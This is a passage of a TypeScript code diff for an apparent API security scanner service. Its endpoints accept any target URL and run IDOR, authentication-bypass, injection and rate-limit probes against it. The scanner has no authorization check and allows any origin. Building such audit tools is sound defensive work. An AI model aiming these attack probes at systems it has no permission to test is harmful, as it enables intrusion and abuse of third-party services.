+    console.log(`[Security Headers] Analysis failed: ${error instanceof Error ? error.message : 'Unknown error'}`);
+    return { findings, headers: {} };
   }
 }
 
 // ============================================================================
-// HTTP API Server
+// Rate Limiting Detection
 // ============================================================================
 
-const engine = new APIScannerEngine();
+async function detectRateLimiting(
+  baseUrl: string,
+  endpoint: string,
+  authHeaders: Record<string, string>
+): Promise<APIScanResult | null> {
+  const cleanUrl = baseUrl.replace(/\/$/, '');
+  const testUrl = `${cleanUrl}${endpoint}`;
+  
+  console.log(`[Rate Limit Test] Testing rate limiting on: ${testUrl}`);
+
+  const rapidRequests = 25;
+  const responses: Array<{ status: number; time: number }> = [];
+
+  for (let i = 0; i < rapidRequests; i++) {
+    try {
+      const start = Date.now();
+      const { response } = await makeHttpRequest(testUrl, {
+        method: 'GET',
+        headers: {
+          'User-Agent': 'APISecurityScanner/2.0',
+          ...authHeaders
+        },
+        timeout: 3000
+      });
+      responses.push({ status: response.status, time: Date.now() - start });
+    } catch {
+      responses.push({ status: 0, time: 0 });
+    }
+  }
+
+  const status429 = responses.filter(r => r.status === 429).length;
+  const status200 = responses.filter(r => r.status === 200).length;
+  const hasRateLimiting = status429 > 0;
+
+  if (!hasRateLimiting && status200 > 20) {
+    return {
+      vulnerabilityType: 'missing-rate-limiting',
+      endpoint,
+      method: 'GET',
+      severity: 'medium',
+      evidence: {
+        requestUrl: testUrl,
+        requestHeaders: authHeaders,
+        responseStatus: 200,
+        responseBody: '',
+        responseTime: 0,
+        totalRequests: rapidRequests,
+        successfulRequests: status200,
+        rateLimitedRequests: status429
+      },
+      description: `No rate limiting detected after ${rapidRequests} rapid requests. The API accepted ${status200} successful requests without throttling.`,
+      remediation: 'Implement rate limiting to prevent brute force attacks, DoS, and abuse. Consider both IP-based and user-based limits. Use standard rate limit headers (X-RateLimit-*).',
+      owaspCategory: 'API04:2023 - Unrestricted Resource Consumption',
+      cvssScore: 5.3
+    };
+  } else if (hasRateLimiting) {
+    // Return info about rate limiting being present (positive finding)
+    const thresholdIndex = responses.findIndex(r => r.status === 429);
+    return {
+      vulnerabilityType: 'rate-limiting-detected',
+      endpoint,
+      method: 'GET',
+      severity: 'low',
+      evidence: {
+        requestUrl: testUrl,
+        requestHeaders: authHeaders,
+        responseStatus: 429,
+        responseBody: '',
+        responseTime: 0,
+        totalRequests: rapidRequests,
+        successfulRequests: status200,
+        rateLimitedRequests: status429,
+        approximateThreshold: thresholdIndex > 0 ? thresholdIndex : rapidRequests
+      },
+      description: `Rate limiting is active. Got ${status429} rate limit responses out of ${rapidRequests} requests. Threshold appears to be around ${thresholdIndex || 'unknown'} requests.`,
+      remediation: 'Rate limiting is properly configured. Ensure limits are appropriate for your use case.',
+      owaspCategory: 'API04:2023 - Unrestricted Resource Consumption'
+    };
+  }
+
+  return null;
+}
+
+// ============================================================================
+// Target Information Gathering
+// ============================================================================
+
+async function gatherTargetInfo(url: string): Promise<TargetInfo> {
+  const cleanUrl = url.replace(/\/$/, '');
+  const hasHttps = cleanUrl.startsWith('https://');
+
+  try {
+    const { response, body } = await makeHttpRequest(cleanUrl, {
+      method: 'GET',
+      headers: { 'User-Agent': 'APISecurityScanner/2.0' },
+      timeout: 15000,
+      redirect: 'follow'
+    });
+
+    const headers: Record<string, string> = {};
+    response.headers.forEach((value, key) => {
+      headers[key] = value;
+    });
+
+    const technologies: string[] = [];
+    
+    // Detect from headers
+    if (headers['server']) technologies.push(headers['server']);
+    if (headers['x-powered-by']) technologies.push(headers['x-powered-by']);
+
+    // Technology detection from body
+    const techPatterns = [
+      { pattern: /express/i, tech: 'Express.js' },
+      { pattern: /next.js|__next/i, tech: 'Next.js' },
+      { pattern: /nginx/i, tech: 'Nginx' },
+      { pattern: /apache/i, tech: 'Apache' },
+      { pattern: /spring/i, tech: 'Spring Boot' },
+      { pattern: /django/i, tech: 'Django' },
+      { pattern: /flask/i, tech: 'Flask' },
+      { pattern: /rails/i, tech: 'Ruby on Rails' },
+      { pattern: /asp\.net/i, tech: 'ASP.NET' },
+      { pattern: /php/i, tech: 'PHP' },
+      { pattern: /laravel/i, tech: 'Laravel' },
+      { pattern: /fastapi/i, tech: 'FastAPI' },
+      { pattern: /graphql/i, tech: 'GraphQL' }
+    ];
+
+    const allText = `${headers['server'] || ''} ${headers['x-powered-by'] || ''} ${body.substring(0, 3000)}`;
+    for (const tp of techPatterns) {
+      if (tp.pattern.test(allText) && !technologies.includes(tp.tech)) {
+        technologies.push(tp.tech);
+      }
+    }
+
+    // Security headers analysis
+    const securityHeaders = {
+      hsts: !!headers['strict-transport-security'],
+      csp: !!headers['content-security-policy'],
+      xContentTypeOptions: !!headers['x-content-type-options'],
+      xFrameOptions: !!headers['x-frame-options'],
+      xXssProtection: !!headers['x-xss-protection'],
+      referrerPolicy: !!headers['referrer-policy'],
+      permissionsPolicy: !!headers['permissions-policy']
+    };
+
+    return {
+      url: cleanUrl,
+      statusCode: response.status,
+      server: headers['server'],
+      technologies,
+      hasHttps,
+      corsPolicy: {
+        allowOrigin: headers['access-control-allow-origin'] || undefined,
+        allowCredentials: headers['access-control-allow-credentials'] || undefined
+      },
+      securityHeaders
+    };
+  } catch (error) {
+    return {
+      url: cleanUrl,
+      statusCode: 0,
+      technologies: [],
+      hasHttps,
+      securityHeaders: {}
+    };
+  }
+}
+
+// ============================================================================
+// Comprehensive Scan Orchestrator
+// ============================================================================
+
+async function runComprehensiveScan(request: ScanRequest): Promise<ScanResponse> {
+  const scanId = generateId();
+  const startTime = Date.now();
+
+  console.log(`\n${'='.repeat(60)}`);
+  console.log(`[Scan ${scanId}] Starting comprehensive API security scan`);
+  console.log(`[Scan ${scanId}] Target: ${request.targetUrl}`);
+  console.log(`${'='.repeat(60)}\n`);
+
+  const results: APIScanResult[] = [];
+  let totalRequests = 0;
+  const maxRequests = request.maxRequests || 200;
+  const rateLimitDelay = request.rateLimitDelay || 100;
+
+  // Build auth headers
+  const authHeaders: Record<string, string> = {
+    'User-Agent': 'APISecurityScanner/2.0 (Security Audit Tool)',
+    'Accept': 'application/json, text/html, */*',
+    ...(request.customHeaders || {})
+  };
+
+  if (request.authToken) {
+    authHeaders['Authorization'] = `Bearer ${request.authToken}`;
+  }
+
+  const endpoints = request.endpoints || [];
+
+  try {
+    // Phase 1: Gather target information
+    console.log(`[Scan ${scanId}] Phase 1: Gathering target information...`);
+    const targetInfo = await gatherTargetInfo(request.targetUrl);
+    totalRequests++;
+
+    // Phase 2: Run selected scan types
+    const scanTypes = request.scanTypes || ['all'];
+
+    const shouldRunAll = scanTypes.includes('all');
+    const shouldRunIDOR = shouldRunAll || scanTypes.includes('idor');
+    const shouldRunAuth = shouldRunAll || scanTypes.includes('auth');
+    const shouldRunInjection = shouldRunAll || scanTypes.includes('injection');
+    const shouldRunMassAssignment = shouldRunAll || scanTypes.includes('mass-assignment');
+    const shouldRunCORS = shouldRunAll || scanTypes.includes('cors');
+    const shouldRunHeaders = shouldRunAll || scanTypes.includes('headers');
+    const shouldRunRateLimit = shouldRunAll || scanTypes.includes('rate-limit');
+
+    // IDOR Testing
+    if (shouldRunIDOR && totalRequests < maxRequests) {
+      console.log(`[Scan ${scanId}] Phase 2a: Running IDOR/BOLA tests...`);
+      const idorResults = await testIDOR(
+        request.targetUrl,
+        endpoints[0] || '/api/users',
+        authHeaders,
+        maxRequests - totalRequests
+      );
+      results.push(...idorResults);
+      totalRequests += idorResults.length * 5; // Estimate
+      await delay(rateLimitDelay);
+    }
+
+    // Authentication Testing
+    if (shouldRunAuth && totalRequests < maxRequests) {
+      console.log(`[Scan ${scanId}] Phase 2b: Running authentication tests...`);
+      const authResults = await testBrokenAuth(
+        request.targetUrl,
+        endpoints,
+        authHeaders,
+        maxRequests - totalRequests
+      );
+      results.push(...authResults);
+      totalRequests += authResults.length * 3;
+      await delay(rateLimitDelay);
+    }
+
+    // Injection Testing
+    if (shouldRunInjection && totalRequests < maxRequests) {
+      console.log(`[Scan ${scanId}] Phase 2c: Running injection tests...`);
+      const injectionResults = await testInjection(
+        request.targetUrl,
+        endpoints,
+        authHeaders,
+        maxRequests - totalRequests
+      );
+      results.push(...injectionResults);
+      totalRequests += injectionResults.length * 4;
+      await delay(rateLimitDelay);
+    }
+
+    // Mass Assignment Testing
+    if (shouldRunMassAssignment && totalRequests < maxRequests) {
+      console.log(`[Scan ${scanId}] Phase 2d: Running mass assignment tests...`);
+      const massAssignResults = await testMassAssignment(
+        request.targetUrl,
+        endpoints,
+        authHeaders,
+        maxRequests - totalRequests
+      );
+      results.push(...massAssignResults);
+      totalRequests += massAssignResults.length * 3;
+      await delay(rateLimitDelay);
+    }
+
+    // CORS Testing
+    if (shouldRunCORS && totalRequests < maxRequests) {
+      console.log(`[Scan ${scanId}] Phase 2e: Running CORS tests...`);
+      const corsResults = await testCORS(request.targetUrl, maxRequests - totalRequests);
+      results.push(...corsResults);
+      totalRequests += corsResults.length * 2;
+      await delay(rateLimitDelay);
+    }
+
+    // Security Headers Analysis
+    if (shouldRunHeaders) {
+      console.log(`[Scan ${scanId}] Phase 2f: Analyzing security headers...`);
+      const { findings: headerFindings } = await analyzeSecurityHeaders(request.targetUrl);
+      results.push(...headerFindings);
+      totalRequests++;
+      await delay(rateLimitDelay);
+    }
+
+    // Rate Limiting Detection
+    if (shouldRunRateLimit && totalRequests < maxRequests) {
+      console.log(`[Scan ${scanId}] Phase 2g: Checking rate limiting...`);
+      const rateLimitResult = await detectRateLimiting(
+        request.targetUrl,
+        endpoints[0] || '/api/users',
+        authHeaders
+      );
+      if (rateLimitResult) {
+        results.push(rateLimitResult);
+      }
+      totalRequests += 25; // Rate limit test makes ~25 requests
+    }
+
+    // Calculate summary
+    const endTime = Date.now();
+    const criticalCount = results.filter(r => r.severity === 'critical').length;
+    const highCount = results.filter(r => r.severity === 'high').length;
+    const mediumCount = results.filter(r => r.severity === 'medium').length;
+    const lowCount = results.filter(r => r.severity === 'low').length;
+
+    // Risk score calculation (0-100)
+    const riskScore = Math.min(100, (
+      criticalCount * 25 +
+      highCount * 15 +
+      mediumCount * 8 +
+      lowCount * 3
+    ));
+
+    console.log(`\n${'='.repeat(60)}`);
+    console.log(`[Scan ${scanId}] Scan completed`);
+    console.log(`[Scan ${scanId}] Total findings: ${results.length}`);
+    console.log(`[Scan ${scanId}] Critical: ${criticalCount}, High: ${highCount}, Medium: ${mediumCount}, Low: ${lowCount}`);
+    console.log(`[Scan ${scanId}] Risk Score: ${riskScore}/100`);
+    console.log(`${'='.repeat(60)}\n`);
+
+    return {
+      success: true,
+      scanId,
+      results,
+      summary: {
+        totalFindings: results.length,
+        critical: criticalCount,
+        high: highCount,
+        medium: mediumCount,
+        low: lowCount,
+        riskScore,
+        duration: endTime - startTime,
+        requestsMade: totalRequests
+      },
+      targetInfo,
+      timestamp: new Date()
+    };
+
+  } catch (error) {
+    console.error(`[Scan ${scanId}] Scan failed:`, error);
+    return {
+      success: false,
+      error: error instanceof Error ? error.message : 'Scan failed unexpectedly',
+      timestamp: new Date()
+    };
+  }
+}
+
+// ============================================================================
+// HTTP Server & Route Handlers
+// ============================================================================
+
+const PORT = process.env.PORT || 3053;
 
 const server = createServer(async (req: IncomingMessage, res: ServerResponse) => {
-  res.setHeader('Access-Control-Allow-Origin', '*');
-  res.setHeader('Access-Control-Allow-Methods', 'GET, POST, DELETE, OPTIONS');
-  res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
+  // Enable CORS for all responses
+  const setCorsHeaders = () => {
+    res.setHeader('Access-Control-Allow-Origin', '*');
+    res.setHeader('Access-Control-Allow-Methods', 'GET, POST, OPTIONS');
+    res.setHeader('Access-Control-Allow-Headers', 'Content-Type, Authorization, X-Requested-With');
+    res.setHeader('Content-Type', 'application/json');
+  };
 
+  setCorsHeaders();
+
+  // Handle OPTIONS preflight
   if (req.method === 'OPTIONS') {
     res.writeHead(204);
     res.end();
     return;
   }
 
-  const url = new URL(req.url || '/', `http://localhost:${PORT}`);
-  const path = url.pathname;
-
-  let body = '';
-  if (req.method === 'POST') {
-    body = await new Promise<string>((resolve) => {
-      req.on('data', chunk => resolve(body + chunk.toString()));
-      req.on('end', () => resolve(body));
-    });
-  }
+  // Parse URL path
+  const url = req.url || '/';
+  const pathname = url.split('?')[0];
+  const query = new URLSearchParams(url.split('?')[1] || '');
 
   try {
-    let response: ApiResponse;
-
-    switch (`${req.method} ${path}`) {
-      case 'GET /health':
-        response = { success: true, data: { status: 'ok', service: 'api-scanner' }, timestamp: new Date() };
-        break;
-
-      case 'POST /api/scans': {
-        const config: ApiScanConfig = JSON.parse(body);
-        response = engine.createScan(config);
-        break;
-      }
-
-      case 'POST /api/scans/run': {
-        const { scanId } = JSON.parse(body);
-        response = await engine.runScan(scanId);
-        break;
-      }
-
-      case 'GET /api/scans/status': {
-        const scanId = url.searchParams.get('scanId') || '';
-        response = engine.getScanStatus(scanId);
-        break;
-      }
-
-      case 'GET /api/scans':
-        response = engine.listScans();
-        break;
-
-      case 'DELETE /api/scans': {
-        const { scanId } = JSON.parse(body);
-        response = engine.deleteScan(scanId);
-        break;
-      }
-
-      case 'POST /api/jwt/analyze': {
-        const { token } = JSON.parse(body);
-        response = engine.analyzeJwt(token);
-        break;
-      }
-
-      case 'GET /api/info':
-        response = {
-          success: true,
-          data: {
-            supportedScans: ['rest', 'graphql', 'jwt', 'discovery'],
-            restTests: [
-              'IDOR Detection',
-              'Broken Authentication',
-              'Excessive Data Exposure',
-              'Rate Limiting Detection',
-              'Mass Assignment',
-              'HTTP Method Tampering',
-              'Parameter Pollution',
-              'SQL Injection',
-              'XSS Detection'
-            ],
-            graphqlTests: [
-              'Introspection Detection',
-              'DoS via Deep Queries',
-              'Alias Bombing',
-              'Field Suggestion',
-              'BOLA Detection'
-            ],
-            jwtTests: [
-              'Algorithm Validation',
-              'None Algorithm Attack',
-              'Algorithm Confusion',
-              'Expiry Validation',
-              'Audience/Issuer Validation'
-            ],
-            discoveryFeatures: [
-              'OpenAPI/Swagger Detection',
-              'GraphQL Endpoint Discovery',
-              'Common API Path Enumeration',
-              'Documentation Discovery'
-            ]
-          },
-          timestamp: new Date()
-        };
-        break;
-
-      default:
-        response = { success: false, error: 'Not found', timestamp: new Date() };
-        res.writeHead(404);
-        res.end(JSON.stringify(response));
-        return;
+    // ============================================================
+    // GET /health - Health Check Endpoint
+    // ============================================================
+    if (pathname === '/health' && req.method === 'GET') {
+      res.writeHead(200);
+      res.end(JSON.stringify({
+        status: 'healthy',
+        service: 'API Security Scanner',
+        version: '2.0.0',
+        uptime: process.uptime(),
+        timestamp: new Date().toISOString(),
+        capabilities: [
+          'IDOR/BOLA Testing',
+          'Broken Authentication Testing',
+          'JWT Security Analysis',
+          'SQL Injection Testing',
+          'NoSQL Injection Testing',
+          'XSS Testing',
+          'Command Injection Testing',
+          'Mass Assignment Testing',
+          'CORS Misconfiguration Testing',
+          'Security Header Analysis',
+          'Rate Limiting Detection'
+        ]
+      }, null, 2));
+      return;
     }
 
-    res.writeHead(200, { 'Content-Type': 'application/json' });
-    res.end(JSON.stringify(response));
-  } catch (error) {
-    const errorResponse: ApiResponse = {
+    // ============================================================
+    // POST /api/scan - Full Comprehensive Security Scan
+    // ============================================================
+    if (pathname === '/api/scan' && req.method === 'POST') {
+      let body = '';
+      
+      await new Promise<void>((resolve) => {
+        req.on('data', chunk => { body += chunk.toString(); });
+        req.on('end', resolve);
+      });
+
+      let scanRequest: ScanRequest;
+      try {
+        scanRequest = JSON.parse(body);
+      } catch {
+        res.writeHead(400);
+        res.end(JSON.stringify({
+          success: false,
+          error: 'Invalid JSON in request body',
+          timestamp: new Date()
+        }));
+        return;
+      }
+
+      // Validate required fields
+      if (!scanRequest.targetUrl) {
+        res.writeHead(400);
+        res.end(JSON.stringify({
+          success: false,
+          error: 'Missing required field: targetUrl',
+          timestamp: new Date()
+        }));
+        return;
+      }
+
+      // Run the comprehensive scan
+      const result = await runComprehensiveScan(scanRequest);
+      const statusCode = result.success ? 200 : 500;
+      
+      res.writeHead(statusCode);
+      res.end(JSON.stringify(result, null, 2));
+      return;
+    }
+
+    // ============================================================
+    // POST /api/test/idor - IDOR Vulnerability Testing Only
+    // ============================================================
+    if (pathname === '/api/test/idor' && req.method === 'POST') {
+      let body = '';
+      
+      await new Promise<void>((resolve) => {
+        req.on('data', chunk => { body += chunk.toString(); });
+        req.on('end', resolve);
+      });
+
+      let config: { targetUrl: string; endpoint?: string; customHeaders?: Record<string, string>; authToken?: string; maxRequests?: number };
+      try {
+        config = JSON.parse(body);
+      } catch {
+        res.writeHead(400);
+        res.end(JSON.stringify({ success: false, error: 'Invalid JSON', timestamp: new Date() }));
+        return;
+      }
+
+      if (!config.targetUrl) {
+        res.writeHead(400);
+        res.end(JSON.stringify({ success: false, error: 'Missing targetUrl', timestamp: new Date() }));
+        return;
+      }
+
+      const authHeaders: Record<string, string> = {
+        'User-Agent': 'APISecurityScanner/2.0',
+        'Accept': 'application/json',
+        ...(config.customHeaders || {})
+      };
+
+      if (config.authToken) {
+        authHeaders['Authorization'] = `Bearer ${config.authToken}`;
+      }
+
+      try {
+        const results = await testIDOR(
+          config.targetUrl,
+          config.endpoint || '/api/users',
+          authHeaders,
+          config.maxRequests || 50
+        );
+
+        res.writeHead(200);
+        res.end(JSON.stringify({
+          success: true,
+          testType: 'idor',
+          results,
+          summary: {
+            totalFindings: results.length,
+            critical: results.filter(r => r.severity === 'critical').length,
+            high: results.filter(r => r.severity === 'high').length,
+            medium: results.filter(r => r.severity === 'medium').length,
+            low: results.filter(r => r.severity === 'low').length
+          },
+          timestamp: new Date()
+        }, null, 2));
+      } catch (error) {
+        res.writeHead(500);
+        res.end(JSON.stringify({
+          success: false,
+          error: error instanceof Error ? error.message : 'IDOR test failed',
+          timestamp: new Date()
+        }));
+      }
+      return;
+    }
+
+    // ============================================================
+    // POST /api/test/auth - Authentication Bypass Testing Only
+    // ============================================================
+    if (pathname === '/api/test/auth' && req.method === 'POST') {
+      let body = '';
+      
+      await new Promise<void>((resolve) => {
+        req.on('data', chunk => { body += chunk.toString(); });
+        req.on('end', resolve);
+      });
+
+      let config: { targetUrl: string; endpoints?: string[]; customHeaders?: Record<string, string>; authToken?: string; maxRequests?: number };
+      try {
+        config = JSON.parse(body);
+      } catch {
+        res.writeHead(400);
+        res.end(JSON.stringify({ success: false, error: 'Invalid JSON', timestamp: new Date() }));
+        return;
+      }
+
+      if (!config.targetUrl) {
+        res.writeHead(400);
+        res.end(JSON.stringify({ success: false, error: 'Missing targetUrl', timestamp: new Date() }));
+        return;
+      }
+
+      const authHeaders: Record<string, string> = {
+        'User-Agent': 'APISecurityScanner/2.0',
+        'Accept': 'application/json',
+        ...(config.customHeaders || {})
+      };
+
+      if (config.authToken) {
+        authHeaders['Authorization'] = `Bearer ${config.authToken}`;
+      }
+
+      try {
+        const results = await testBrokenAuth(
+          config.targetUrl,
+          config.endpoints || [],
+          authHeaders,
+          config.maxRequests || 30
+        );
+
+        res.writeHead(200);
+        res.end(JSON.stringify({
+          success: true,
+          testType: 'authentication',
+          results,
+          summary: {
+            totalFindings: results.length,
+            critical: results.filter(r => r.severity === 'critical').length,
+            high: results.filter(r => r.severity === 'high').length,
+            medium: results.filter(r => r.severity === 'medium').length,
+            low: results.filter(r => r.severity === 'low').length
+          },
+          timestamp: new Date()
+        }, null, 2));
+      } catch (error) {
+        res.writeHead(500);
+        res.end(JSON.stringify({
+          success: false,
+          error: error instanceof Error ? error.message : 'Authentication test failed',
+          timestamp: new Date()
+        }));
+      }
+      return;
+    }
+
+    // ============================================================
+    // POST /api/test/injection - Injection Vulnerability Testing Only
+    // ============================================================
+    if (pathname === '/api/test/injection' && req.method === 'POST') {
+      let body = '';
+      
+      await new Promise<void>((resolve) => {
+        req.on('data', chunk => { body += chunk.toString(); });
+        req.on('end', resolve);
+      });
+
+      let config: { targetUrl: string; endpoints?: string[]; customHeaders?: Record<string, string>; authToken?: string; maxRequests?: number };
+      try {
+        config = JSON.parse(body);
+      } catch {
+        res.writeHead(400);
+        res.end(JSON.stringify({ success: false, error: 'Invalid JSON', timestamp: new Date() }));
+        return;
+      }
+
+      if (!config.targetUrl) {
+        res.writeHead(400);
+        res.end(JSON.stringify({ success: false, error: 'Missing targetUrl', timestamp: new Date() }));
+        return;
+      }
+
+      const authHeaders: Record<string, string> = {
+        'User-Agent': 'APISecurityScanner/2.0',
+        'Accept': 'application/json',
+        ...(config.customHeaders || {})
+      };
+
+      if (config.authToken) {
+        authHeaders['Authorization'] = `Bearer ${config.authToken}`;
+      }
+
+      try {
+        const results = await testInjection(
+          config.targetUrl,
+          config.endpoints || [],
+          authHeaders,
+          config.maxRequests || 80
+        );
+
+        res.writeHead(200);
+        res.end(JSON.stringify({
+          success: true,
+          testType: 'injection',
+          results,
+          summary: {
+            totalFindings: results.length,
+            critical: results.filter(r => r.severity === 'critical').length,
+            high: results.filter(r => r.severity === 'high').length,
+            medium: results.filter(r => r.severity === 'medium').length,
+            low: results.filter(r => r.severity === 'low').length,
+            breakdown: {
+              sqli: results.filter(r => r.vulnerabilityType.includes('sql')).length,
+              nosql: results.filter(r => r.vulnerabilityType.includes('nosql')).length,
+              xss: results.filter(r => r.vulnerabilityType.includes('xss')).length,
+              command: results.filter(r => r.vulnerabilityType.includes('command')).length
+            }
+          },
+          timestamp: new Date()
+        }, null, 2));
+      } catch (error) {
+        res.writeHead(500);
+        res.end(JSON.stringify({
+          success: false,
+          error: error instanceof Error ? error.message : 'Injection test failed',
+          timestamp: new Date()
+        }));
+      }
+      return;
+    }
+
+    // ============================================================
+    // Default: 404 Not Found
+    // ============================================================
+    res.writeHead(404);
+    res.end(JSON.stringify({
       success: false,
-      error: error instanceof Error ? error.message : 'Internal server error',
+      error: 'Not Found',
+      availableEndpoints: {
+        'POST /api/scan': 'Full comprehensive API security scan',
+        'POST /api/test/idor': 'IDOR/BOLA vulnerability testing',
+        'POST /api/test/auth': 'Authentication bypass testing',
+        'POST /api/test/injection': 'Injection vulnerability testing (SQLi, NoSQL, XSS, Command)',
+        'GET /health': 'Health check and service information'
+      },
       timestamp: new Date()
-    };
-    res.writeHead(500, { 'Content-Type': 'application/json' });
-    res.end(JSON.stringify(errorResponse));
+    }, null, 2));
+
+  } catch (error) {
+    console.error('Server error:', error);
+    res.writeHead(500);
+    res.end(JSON.stringify({
+      success: false,
+      error: 'Internal server error',
+      timestamp: new Date()
+    }));
   }
 });
 
-const PORT = 3053;
-
+// Start the server
 server.listen(PORT, () => {
-  console.log(`[API Security Scanner] Running on port ${PORT}`);
-  console.log(`[API Security Scanner] Endpoints:`);
-  console.log(`  GET  /health                      - Health check`);
-  console.log(`  POST /api/scans                   - Create scan`);
-  console.log(`  POST /api/scans/run               - Run scan`);
-  console.log(`  GET  /api/scans/status?scanId=X    - Get scan status`);
-  console.log(`  GET  /api/scans                   - List scans`);
-  console.log(`  DELETE /api/scans                 - Delete scan`);
-  console.log(`  POST /api/jwt/analyze             - Analyze JWT token`);
-  console.log(`  GET  /api/info                    - Service info`);
+  console.log(`
+╔══════════════════════════════════════════════════════════════╗
+║                                                              ║
+║   🛡️  API Security Scanner v2.0 - Production Ready          ║
+║                                                              ║
+║   Service running on port: ${PORT}                             ║
+║                                                              ║
+║   Available Endpoints:                                       ║
+║   • POST /api/scan          - Full security scan             ║
+║   • POST /api/test/idor     - IDOR testing                   ║
+║   • POST /api/test/auth     - Auth bypass testing            ║
+║   • POST /api/test/injection - Injection testing             ║
+║   • GET  /health            - Health check                   ║
+║                                                              ║
+╚══════════════════════════════════════════════════════════════╝
+  `);
 });
 
-export default server;
+export { server, PORT };
